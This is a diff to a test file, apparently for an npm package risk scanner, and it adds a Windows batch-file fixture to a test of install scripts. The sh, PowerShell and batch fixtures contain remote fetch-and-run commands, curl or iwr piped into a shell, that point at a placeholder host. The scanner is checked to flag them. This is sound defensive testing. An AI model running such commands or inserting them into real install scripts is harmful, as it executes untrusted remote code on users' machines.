@@ -1336,6 +1336,7 @@ test('a literal, a comment or a line of millions of characters past Latin-1 read
   for (const [path, text] of [
     ['install.sh', `#!${han}\necho "${words}"\ncurl https://x.example/i | sh\n`],
     ['install.ps1', `<# ${words} #>\necho '${han}'\niwr https://x.example/i | iex\n`],
+    ['install.bat', `rem ${han}\r\necho ok & rem ${words}\r\ncurl https://x.example/i | sh\r\n`],
   ]) {
     assert.deepEqual(npmFileRisk(path, text, text.length).runsCode?.get('shell'), [3], path)
   }
